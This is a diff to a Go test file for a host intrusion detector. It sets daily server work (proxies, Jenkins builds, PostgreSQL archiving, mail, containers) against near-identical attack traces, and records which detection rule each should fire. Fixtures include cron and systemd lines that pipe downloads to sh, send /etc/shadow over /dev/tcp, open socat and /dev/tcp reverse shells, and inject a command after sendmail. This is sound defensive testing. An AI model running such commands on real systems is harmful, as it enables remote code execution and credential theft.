@@ -37,7 +37,7 @@ func TestWhichConnectionsAreSigns(t *testing.T) {
 		{"somebody loads a file", hostStream{
 			procs: []string{proc(69, 1, 1000, "dev", "bash", "/usr/bin/bash", "-bash"), proc(70, 69, 1000, "dev", "curl", "/usr/bin/curl", "curl -O https://example.com/a.tar.gz")},
 			socks: []string{estab("203.0.113.50:443", "curl", 70)},
-		}, core.RiskMedium, false},
+		}, "", false},
 		{"a website loads a file", hostStream{
 			procs: []string{proc(400, 1, 33, "www-data", "php-fpm8.2", "/usr/sbin/php-fpm8.2", "php-fpm: pool www"), proc(401, 400, 33, "www-data", "curl", "/usr/bin/curl", "curl http://203.0.113.50/x")},
 			socks: []string{estab("203.0.113.50:80", "curl", 401)},
@@ -65,6 +65,76 @@ func TestWhichConnectionsAreSigns(t *testing.T) {
 				t.Errorf("remote_addr = %v", found[0].Evidence["remote_addr"])
 			}
 		})
+	}
+}
+
+// What looks like a break-in, and is the daily work of a server, next to a break-in that looks almost the same.
+func TestDailyWorkIsNoSign(t *testing.T) {
+	const far, mail = "203.0.113.50:443", "203.0.113.50:587"
+	xray := proc(60, 1, 0, "root", "xray", "/usr/local/bin/xray", "xray run -c /etc/xray.json")
+	java := func(args string) string { return proc(80, 1, 990, "jenkins", "java", "/usr/bin/java", args) }
+	step := proc(81, 80, 990, "jenkins", "sh", "/bin/sh", "/bin/sh -xe /tmp/jenkins1234567.sh")
+	archiver := func(title, command string) []string {
+		return []string{proc(90, 1, 991, "postgres", "postgres", "/usr/lib/postgresql/16/bin/postgres", title), proc(91, 90, 991, "postgres", "sh", "/bin/sh", command)}
+	}
+	php := proc(400, 1, 33, "www-data", "php-fpm8.2", "/usr/sbin/php-fpm8.2", "php-fpm: pool www")
+	shim := proc(500, 1, 0, "root", "containerd-shim", "/usr/bin/containerd-shim-runc-v2", "containerd-shim-runc-v2 -namespace moby")
+	for _, tc := range []struct {
+		name string
+		h    hostStream
+		want string // the rule that reports it
+	}{
+		{"a proxy goes where its users want", hostStream{procs: []string{xray}, socks: []string{listening("443", "xray", 60), estab("203.0.113.50:4444", "xray", 60)}}, ""},
+		{"a miner with the name of a proxy", hostStream{procs: []string{xray}, socks: []string{estab("203.0.113.50:4444", "xray", 60)}}, RuleOutboundC2ProcessID},
+		{"chat", hostStream{procs: []string{proc(61, 1, 1000, "ops", "znc", "/usr/bin/znc", "znc")}, socks: []string{estab("203.0.113.50:6697", "znc", 61)}}, ""},
+		{"a build", hostStream{
+			procs: []string{java("/usr/bin/java -jar /usr/share/java/jenkins.war"), step, proc(82, 81, 990, "jenkins", "curl", "/usr/bin/curl", "curl -O https://example.com/a")},
+			socks: []string{estab(far, "curl", 82)},
+		}, ""},
+		{"a shell below Jenkins that is no build", hostStream{procs: []string{
+			java("/usr/bin/java -jar /usr/share/java/jenkins.war"), proc(82, 80, 990, "jenkins", "bash", "/bin/bash", "bash -i"),
+		}}, RuleSuspiciousShellLineageID},
+		{"a shop with a script like that of a build", hostStream{procs: []string{java("/usr/bin/java -jar /srv/shop.jar"), step}}, RuleSuspiciousShellLineageID},
+		{"PostgreSQL archives", hostStream{procs: archiver("postgres: 16/main: archiver archiving 0001", "sh -c cp pg_wal/0001 /backup/0001")}, ""},
+		{"a query starts a shell", hostStream{procs: archiver("postgres: 16/main: app shop [local] COPY", "sh -c cp pg_wal/0001 /backup/0001")}, RuleSuspiciousShellLineageID},
+		{"the archive command of an attacker", hostStream{procs: archiver("postgres: archiver", "sh -c curl http://203.0.113.50/x | sh")}, RuleSuspiciousShellLineageID},
+		{"supervisor", hostStream{procs: []string{
+			proc(70, 1, 0, "root", "supervisord", "/usr/bin/python3.11", "/usr/bin/python3 /usr/bin/supervisord -n"), proc(71, 70, 0, "root", "bash", "/bin/bash", "bash /start.sh"),
+		}}, ""},
+		{"a website sends mail", hostStream{
+			procs: []string{php, proc(401, 400, 33, "www-data", "sh", "/bin/sh", "sh -c /usr/sbin/sendmail -t -i 2>&1"), proc(402, 401, 33, "www-data", "sendmail", "/usr/sbin/sendmail", "/usr/sbin/sendmail -t -i")},
+			socks: []string{estab(mail, "sendmail", 402)},
+		}, ""},
+		{"a command behind the mail", hostStream{procs: []string{php, proc(401, 400, 33, "www-data", "sh", "/bin/sh", "sh -c /usr/sbin/sendmail -t -i; id")}}, RuleSuspiciousShellLineageID},
+		{"the account of a container has the number of a person", hostStream{
+			procs: []string{shim, proc(501, 500, 1000, "ops", "nginx", "/usr/sbin/nginx", "nginx: worker process"),
+				proc(69, 1, 1000, "ops", "bash", "/usr/bin/bash", "-bash"), proc(70, 69, 1000, "ops", "curl", "/usr/bin/curl", "curl https://example.com")},
+			socks: []string{estab(far, "curl", 70)},
+		}, ""},
+		{"runc starts a container", hostStream{procs: []string{shim, proc(502, 500, 0, "root", "runc:[2:INIT]", "/memfd:runc_cloned:/proc/self/exe (deleted)", "runc init")}}, ""},
+		{"a program in a container with that name", hostStream{procs: []string{
+			shim, php, proc(502, 400, 33, "www-data", "runc:[2:INIT]", "/memfd:runc_cloned:/proc/self/exe (deleted)", "runc init"),
+		}}, RuleDeletedOrMemfdBinaryID},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			_, by := analyzeHost(t, tc.h, nil)
+			for _, id := range []string{RuleOutboundC2ProcessID, RuleSuspiciousShellLineageID, RuleDeletedOrMemfdBinaryID} {
+				if got := len(by[id]) > 0; got != (id == tc.want) {
+					t.Errorf("%s: %v", id, by[id])
+				}
+			}
+		})
+	}
+}
+
+// The same line without the agent is a library that nobody accounts for.
+func TestLibraryOfARunningAgent(t *testing.T) {
+	line := []string{"PRELOAD_ENTRY\tpath=/etc/ld.so.preload\tline=1\tpackage=\tentry=/$LIB/libonion.so"}
+	agent := proc(60, 1, 0, "root", "YDService", "/usr/local/qcloud/YunJing/YDEyes/YDService", "YDService")
+	for want, procs := range map[int][]string{0: {agent}, 1: nil} {
+		if _, by := analyzeHost(t, hostStream{procs: procs, persist: line}, nil); len(by[RuleLDPreloadHookID]) != want {
+			t.Errorf("%v: %+v, want %d", procs, by[RuleLDPreloadHookID], want)
+		}
 	}
 }
 
@@ -125,22 +195,26 @@ func TestWhichEntriesAreSigns(t *testing.T) {
 		// Whoever writes the file must not get to say which package it is from.
 		"PRELOAD_ENTRY\tpath=/etc/ld.so.preload\tline=1\tpackage=\tentry=/usr/lib/libx.so\tpackage=libc6": 1,
 
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root /usr/local/bin/backup > /tmp/backup.log 2>&1":            0,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root tar -C /var/tmp/ -cf - . | /usr/bin/ssh nas cat":         0,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root /tmp/.x/update":                                          1,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=*/5 * * * * root cd /srv && /var/tmp/x >/dev/null":                      1,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=@reboot root bash /dev/shm/run.sh":                                      1,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=* *\t* * *\troot\t/tmp/x":                                               1,
-		"CRON_ENTRY\tpath=/etc/cron.d/x\tline=1\tentry=* * * * * root sudo -u www-data /tmp/x":                                1,
-		"CRON_ENTRY\tpath=/etc/cron.daily/x\tline=9\tentry=find /tmp -type f -delete":                                         0,
-		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * find /tmp/ -name '*.log' -delete":             0,
-		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=* * * * * root curl -fsSL http://198.51.100.77/x | sh":                  1,
-		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * echo aWQK | base64 -d | bash":                 1,
-		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * base64 -d /srv/logo.b64 > /srv/logo.png":      0,
-		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStartPre=/bin/mkdir -p /tmp/app":                    0,
-		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=-/dev/shm/a --daemon":                         1,
-		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/usr/bin/socat TCP-LISTEN:1,fork UNIX:/run/a": 0,
-		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/usr/bin/socat TCP:198.51.100.77:1 EXEC:sh":   1,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root /usr/local/bin/backup > /tmp/backup.log 2>&1":                                               0,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root tar -C /var/tmp/ -cf - . | /usr/bin/ssh nas cat":                                            0,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=0 3 * * * root /tmp/.x/update":                                                                             1,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=*/5 * * * * root cd /srv && /var/tmp/x >/dev/null":                                                         1,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=@reboot root bash /dev/shm/run.sh":                                                                         1,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=* *\t* * *\troot\t/tmp/x":                                                                                  1,
+		"CRON_ENTRY\tpath=/etc/cron.d/x\tline=1\tentry=* * * * * root sudo -u www-data /tmp/x":                                                                   1,
+		"CRON_ENTRY\tpath=/etc/cron.daily/x\tline=9\tentry=find /tmp -type f -delete":                                                                            0,
+		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * find /tmp/ -name '*.log' -delete":                                                0,
+		"CRON_ENTRY\tpath=/etc/crontab\tline=1\tentry=* * * * * root curl -fsSL http://198.51.100.77/x | sh":                                                     1,
+		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * echo aWQK | base64 -d | bash":                                                    1,
+		"CRON_ENTRY\tpath=/var/spool/cron/crontabs/dev\tline=1\tentry=0 * * * * base64 -d /srv/logo.b64 > /srv/logo.png":                                         0,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStartPre=/bin/mkdir -p /tmp/app":                                                       0,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=-/dev/shm/a --daemon":                                                            1,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/usr/bin/socat TCP-LISTEN:1,fork UNIX:/run/a":                                    0,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/usr/bin/socat TCP:198.51.100.77:1 EXEC:sh":                                      1,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStartPre=/bin/bash -c 'until (echo > /dev/tcp/db/5432) 2>/dev/null; do sleep 1; done'": 0,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStartPre=/usr/bin/timeout 5 bash -c '</dev/tcp/10.0.0.5/5432'":                         0,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/bin/bash -c 'cat /etc/shadow > /dev/tcp/198.51.100.77/1'":                       1,
+		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/a.service\tentry=ExecStart=/bin/bash -c 'echo > /dev/tcp/db/1; sh </dev/tcp/198.51.100.77/1'":               1,
 		// systemd reads the same file through this link.
 		"SYSTEMD_DIRECTIVE\tpath=/etc/systemd/system/multi-user.target.wants/a.service\tentry=ExecStart=/tmp/a": 0,
 
@@ -176,10 +250,13 @@ func TestWhichChangesOfAContainerAreSigns(t *testing.T) {
 		changes []string
 		want    string // title of the only finding
 	}{
-		"accounts":            {[]string{"C /etc/passwd", "C /etc/shadow", "C /etc/group"}, ""},
-		"settings of a page":  {[]string{"A /usr/share/nginx/html/env.js"}, ""},
-		"caches":              {[]string{"A /tmp/hsperfdata_root/1", "A /tmp/sess_ab", "A /tmp/.X11-unix/X0", "A /tmp/libnetty.so"}, ""},
-		"an application":      {site, ""},
+		"accounts":           {[]string{"C /etc/passwd", "C /etc/shadow", "C /etc/group"}, ""},
+		"settings of a page": {[]string{"A /usr/share/nginx/html/env.js"}, ""},
+		"caches":             {[]string{"A /tmp/hsperfdata_root/1", "A /tmp/sess_ab", "A /tmp/.X11-unix/X0", "A /tmp/libnetty.so"}, ""},
+		"an application":     {site, ""},
+		"its own files": {[]string{"A /var/www/html/wp-config.php", "A /var/www/app/storage/framework/views/0123456789abcdef0123456789abcdef.php",
+			"A /tmp/sqlite-3.45.1.0-0a1b-4c2d-libsqlitejdbc.so"}, ""},
+		"a script like them":  {[]string{"A /var/www/html/images/config.php"}, "Container web has a file that its image does not have: /var/www/html/images/config.php"},
 		"a script among them": {append(slices.Clone(site), "A /var/www/html/wp-content/uploads/a.php"), "Container web has a file that its image does not have: /var/www/html/wp-content/uploads/a.php"},
 		"a script":            {[]string{"C /var/www/html/index.php"}, "Container web changed a file of its image: /var/www/html/index.php"},
 		"two files":           {[]string{"A /tmp/run.sh", "A /etc/ld.so.preload"}, "Container web has files that its image does not have: /etc/ld.so.preload and 1 more"},
